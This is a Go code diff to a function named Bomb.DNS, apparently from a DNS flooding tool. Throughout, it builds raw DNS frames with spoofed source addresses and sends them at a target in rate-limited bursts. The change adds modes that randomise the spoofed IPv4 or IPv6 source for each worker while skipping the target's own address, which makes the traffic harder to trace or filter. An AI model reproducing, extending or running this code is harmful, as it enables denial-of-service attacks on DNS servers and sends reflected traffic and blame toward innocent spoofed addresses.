@@ -40,8 +40,16 @@ func (b *Bomb) DNS(ctx context.Context, limiter *rate.Limiter, requestIP string,
 	var fakeMaxLen int
 	fakeReady := false
 	// fakeBase6 is the -fip prefix when it's an IPv6 literal; fakeV6 then selects
-	// the IPv6 frame build/patch + compressible source generator instead of IPv4.
+	// the IPv6 frame build/patch + source generator instead of IPv4. -rfipv6 forces
+	// the v6 path (random host bits under the -fip prefix); -rfipv4 forces v4
+	// (random source over 1.0.0.0–10.254.254.254, so -fip need not be set).
 	fakeBase6, fakeV6 := parseFakeIPv6(b.FakeIP)
+	if b.RandomFromIPv6 {
+		fakeV6 = true
+	}
+	if b.RandomFromIPv4 {
+		fakeV6 = false
+	}
 	dstIP := net.ParseIP(requestIP)
 	if b.FakeIF != "" {
 		srcMAC, errS := net.ParseMAC(b.FakeSourceMac)
@@ -51,7 +59,7 @@ func (b *Bomb) DNS(ctx context.Context, limiter *rate.Limiter, requestIP string,
 			log.Printf("fake: parse src MAC %q: %v", b.FakeSourceMac, errS)
 		case errD != nil:
 			log.Printf("fake: parse dst MAC %q: %v", b.FakeTargetMac, errD)
-		case !fakeV6 && startingFakeIP(b.FakeIP, 0) == nil:
+		case !fakeV6 && !b.RandomFromIPv4 && startingFakeIP(b.FakeIP, 0) == nil:
 			log.Printf("fake: invalid -fip %q (need an IPv4 or IPv6 address)", b.FakeIP)
 		case fakeV6 && (dstIP == nil || dstIP.To4() != nil):
 			log.Printf("fake: -fip is IPv6 so -r %q must also be IPv6", requestIP)
@@ -107,7 +115,9 @@ func (b *Bomb) DNS(ctx context.Context, limiter *rate.Limiter, requestIP string,
 				}
 				defer handle.Close()
 
-				srcIP := startingFakeIP(b.FakeIP, workerID) // IPv4 rotation state (unused on the v6 path)
+				srcIP := startingFakeIP(b.FakeIP, workerID) // IPv4 rotation state (unused on the v6/random paths)
+				rng := newFakeRand(workerID)                // per-worker PRNG (only used in -rfipv4/-rfipv6 modes)
+				randV4 := make(net.IP, 4)                   // reused scratch for the random IPv4 source
 				scratch := make([]byte, fakeMaxLen)
 
 				batchSize := limiter.Burst()
@@ -123,7 +133,16 @@ func (b *Bomb) DNS(ctx context.Context, limiter *rate.Limiter, requestIP string,
 						srcPort := uint16(curr%50000 + 3000)
 
 						var frame []byte
-						if fakeV6 {
+						switch {
+						case fakeV6 && b.RandomFromIPv6:
+							// Random host bits under the -fip prefix; skip the target's
+							// own address in the unlikely event of a collision.
+							sip := randomFakeIPv6(rng, fakeBase6)
+							if sip.Equal(dstIP) {
+								sip[15]++
+							}
+							frame = patchFakeFrame6(scratch, fakeFrames[curr%domainCount], sip, dstIP, srcPort)
+						case fakeV6:
 							// Generate a ::-compressible spoofed source; skip the
 							// target's own address in the unlikely event of a collision.
 							sip := nextFakeIPv6(fakeBase6, workerID, curr)
@@ -131,7 +150,15 @@ func (b *Bomb) DNS(ctx context.Context, limiter *rate.Limiter, requestIP string,
 								sip[15]++
 							}
 							frame = patchFakeFrame6(scratch, fakeFrames[curr%domainCount], sip, dstIP, srcPort)
-						} else {
+						case b.RandomFromIPv4:
+							// Random source in 1.0.0.0–10.254.254.254; redraw on the
+							// rare collision with the target's own address.
+							sip := randomFakeIPv4(rng, randV4)
+							for sip.Equal(dstIP) {
+								sip = randomFakeIPv4(rng, randV4)
+							}
+							frame = patchFakeFrame(scratch, fakeFrames[curr%domainCount], sip, srcPort)
+						default:
 							// Rotate the spoofed source IP; reset every /16 wrap and
 							// skip the target's own address.
 							if curr%65535 == 0 {
